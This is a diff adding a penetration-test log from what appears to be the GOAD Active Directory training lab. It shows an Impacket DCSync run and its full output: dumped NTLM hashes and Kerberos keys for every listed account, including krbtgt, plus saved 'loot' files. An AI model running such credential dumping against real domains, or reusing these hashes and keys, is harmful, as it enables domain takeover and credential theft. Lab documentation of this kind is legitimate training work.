@@ -1,0 +1,94 @@
+# 2026-06-27T10:24:29-10:00
+# phase: 4.5_domain-dominance
+# tag:   01_dcsync-north
+# command: bash /home/kali/Desktop/GOAD-DOC/4.5_domain-dominance/_helpers/dcsync_north.sh
+---
+
+[*] DCSync north.sevenkingdoms.local (Administrator from ccache)
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+[*] Dumping Domain Credentials (domain\uid:rid:lmhash:nthash)
+[*] Using the DRSUAPI method to get NTDS.DIT secrets
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:dbd13e1c4e338284ac4e9874f7de6ef4:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:b5ef57be25b22378e4258051c0b71537:::
+vagrant:1000:aad3b435b51404eeaad3b435b51404ee:e02bc503339d51f71d913c245d35b50b:::
+arya.stark:1110:aad3b435b51404eeaad3b435b51404ee:4f622f4cd4284a887228940e2ff4e709:::
+eddard.stark:1111:aad3b435b51404eeaad3b435b51404ee:d977b98c6c9282c5c478be1d97b237b8:::
+catelyn.stark:1112:aad3b435b51404eeaad3b435b51404ee:cba36eccfd9d949c73bc73715364aff5:::
+robb.stark:1113:aad3b435b51404eeaad3b435b51404ee:831486ac7f26860c9e2f51ac91e1a07a:::
+sansa.stark:1114:aad3b435b51404eeaad3b435b51404ee:b777555c2e2e3716e075cc255b26c14d:::
+brandon.stark:1115:aad3b435b51404eeaad3b435b51404ee:84bbaa1c58b7f69d2192560a3f932129:::
+rickon.stark:1116:aad3b435b51404eeaad3b435b51404ee:7978dc8a66d8e480d9a86041f8409560:::
+hodor:1117:aad3b435b51404eeaad3b435b51404ee:337d2667505c203904bd899c6c95525e:::
+jon.snow:1118:aad3b435b51404eeaad3b435b51404ee:b8d76e56e9dac90539aff05e3ccb1755:::
+samwell.tarly:1119:aad3b435b51404eeaad3b435b51404ee:f5db9e027ef824d029262068ac826843:::
+jeor.mormont:1120:aad3b435b51404eeaad3b435b51404ee:6dccf1c567c56a40e56691a723a49664:::
+sql_svc:1121:aad3b435b51404eeaad3b435b51404ee:84a5092f53390ea48d660be52b93b804:::
+WINTERFELL$:1001:aad3b435b51404eeaad3b435b51404ee:0db5048d7991168d005f1f2bc3b2704c:::
+CASTELBLACK$:1105:aad3b435b51404eeaad3b435b51404ee:f1d172bc02cb2675fbaaf7205d0b6c0d:::
+SEVENKINGDOMS$:1104:aad3b435b51404eeaad3b435b51404ee:4aeced3d828104204383394c78da6c5e:::
+[*] Kerberos keys grabbed
+Administrator:aes256-cts-hmac-sha1-96:e7aa0f8a649aa96fab5ed9e65438392bfc549cb2695ac4237e97996823619972
+Administrator:aes128-cts-hmac-sha1-96:bb7b6aed58a7a395e0e674ac76c28aa0
+Administrator:des-cbc-md5:fe58cdcd13a43243
+krbtgt:aes256-cts-hmac-sha1-96:9625e613604c3ddfd4ed8da7764ab133df0fc2ff592d820834ac1b24f10c3527
+krbtgt:aes128-cts-hmac-sha1-96:cedc8e371773053de89f66169c8d8355
+krbtgt:des-cbc-md5:d0911694add6ecdc
+vagrant:aes256-cts-hmac-sha1-96:aa97635c942315178db04791ffa240411c36963b5a5e775e785c6bd21dd11c24
+vagrant:aes128-cts-hmac-sha1-96:0d7c6160ffb016857b9af96c44110ab1
+vagrant:des-cbc-md5:16dc9e8ad3dfc47f
+arya.stark:aes256-cts-hmac-sha1-96:2001e8fb3da02f3be6945b4cce16e6abdd304974615d6feca7d135d4009d4f7d
+arya.stark:aes128-cts-hmac-sha1-96:8477cba28e7d7cfe5338d172a23d74df
+arya.stark:des-cbc-md5:13525243d6643285
+eddard.stark:aes256-cts-hmac-sha1-96:f6b4d01107eb34c0ecb5f07d804fa9959dce6643f8e4688df17623b847ec7fc4
+eddard.stark:aes128-cts-hmac-sha1-96:5f9b06a24b90862367ec221a11f92203
+eddard.stark:des-cbc-md5:8067f7abecc7d346
+catelyn.stark:aes256-cts-hmac-sha1-96:c8302e270b04252251de40b2bd5fba37395b55d5ed9ac95e03213dc739827283
+catelyn.stark:aes128-cts-hmac-sha1-96:50ce7e2ad069fa40fb2bc7f5f9643d93
+catelyn.stark:des-cbc-md5:6b314670a2f84cfb
+robb.stark:aes256-cts-hmac-sha1-96:d7df5069178bbc93fdc34bbbcb8e374fd75c44d6ce51000f24688925cc4d9c2a
+robb.stark:aes128-cts-hmac-sha1-96:b2965905e68356d63fedd9904357cc42
+robb.stark:des-cbc-md5:c4b62c797f5dd01f
+sansa.stark:aes256-cts-hmac-sha1-96:a268e7a385f4f165c6489c18a3bdeb52c5e505050449c6f9aeba4bc06a7fcbed
+sansa.stark:aes128-cts-hmac-sha1-96:e2e6e885f6f4d3e25d759ea624961392
+sansa.stark:des-cbc-md5:4c7c16e3f74cc4d3
+brandon.stark:aes256-cts-hmac-sha1-96:6dd181186b68898376d3236662f8aeb8fa68e4b5880744034d293d18b6753b10
+brandon.stark:aes128-cts-hmac-sha1-96:9de3581a163bd056073b71ab23142d73
+brandon.stark:des-cbc-md5:76e61fda8a4f5245
+rickon.stark:aes256-cts-hmac-sha1-96:79ffda34e5b23584b3bd67c887629815bb9ab8a1952ae9fda15511996587dcda
+rickon.stark:aes128-cts-hmac-sha1-96:d4a0669b1eff6caa42f2632ebca8cd8d
+rickon.stark:des-cbc-md5:b9ec3b8f2fd9d98a
+hodor:aes256-cts-hmac-sha1-96:a33579ec769f3d6477a98e72102a7f8964f09a745c1191a705d8e1c3ab6e4287
+hodor:aes128-cts-hmac-sha1-96:929126dcca8c698230b5787e8f5a5b60
+hodor:des-cbc-md5:d5764373f2545dfd
+jon.snow:aes256-cts-hmac-sha1-96:5a1bc13364e758131f87a1f37d2f1b1fa8aa7a4be10e3fe5a69e80a5c4c408fb
+jon.snow:aes128-cts-hmac-sha1-96:d8bc99ccfebe2d6e97d15f147aa50e8b
+jon.snow:des-cbc-md5:084358ceb3290d7c
+samwell.tarly:aes256-cts-hmac-sha1-96:b66738c4d2391b0602871d0a5cd1f9add8ff6b91dcbb7bc325dc76986496c605
+samwell.tarly:aes128-cts-hmac-sha1-96:3943b4ac630b0294d5a4e8b940101fae
+samwell.tarly:des-cbc-md5:5efed0e0a45dd951
+jeor.mormont:aes256-cts-hmac-sha1-96:be10f893afa35457fcf61ecc40dc032399b7aee77c87bb71dd2fe91411d2bd50
+jeor.mormont:aes128-cts-hmac-sha1-96:1b0a98958e19d6092c8e8dc1d25c788b
+jeor.mormont:des-cbc-md5:1a68641a3e9bb6ea
+sql_svc:aes256-cts-hmac-sha1-96:24d57467625d5510d6acfddf776264db60a40c934fcf518eacd7916936b1d6af
+sql_svc:aes128-cts-hmac-sha1-96:01290f5b76c04e39fb2cb58330a22029
+sql_svc:des-cbc-md5:8645d5cd402f16c7
+WINTERFELL$:aes256-cts-hmac-sha1-96:7ff16fe916b2c77d5c39e7a178eceb63bb577c8c230da013d7bfad92a06d717d
+WINTERFELL$:aes128-cts-hmac-sha1-96:a5cd842d3548551a4ea8443ba8cf72da
+WINTERFELL$:des-cbc-md5:f7d01aa461ea9423
+CASTELBLACK$:aes256-cts-hmac-sha1-96:f6ec8795afd749e345767c8ef3c7adfac3bf59633183831669004873c43999af
+CASTELBLACK$:aes128-cts-hmac-sha1-96:1409316688d828af3647cdf991cf23c7
+CASTELBLACK$:des-cbc-md5:8c9e4351326dfe94
+SEVENKINGDOMS$:aes256-cts-hmac-sha1-96:bf98f6dcecd741eacc0aaa7d784d33694b9a1decfd8330b64138d955706d1a8a
+SEVENKINGDOMS$:aes128-cts-hmac-sha1-96:d242e9e480285362727a8edb22ef4567
+SEVENKINGDOMS$:des-cbc-md5:ef910b64c16be5fd
+[*] Cleaning up... 
+
+[*] Loot files:
+-rw-rw-r-- 1 kali kali 1616 Jun 27 10:24 /home/kali/Desktop/GOAD-DOC/4.5_domain-dominance/_loot/dcsync_north.ntds
+-rw-rw-r-- 1 kali kali    0 Jun 27 10:24 /home/kali/Desktop/GOAD-DOC/4.5_domain-dominance/_loot/dcsync_north.ntds.cleartext
+-rw-rw-r-- 1 kali kali 3771 Jun 27 10:24 /home/kali/Desktop/GOAD-DOC/4.5_domain-dominance/_loot/dcsync_north.ntds.kerberos
+
+[*] krbtgt hash (the keys to the north kingdom):
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:b5ef57be25b22378e4258051c0b71537:::
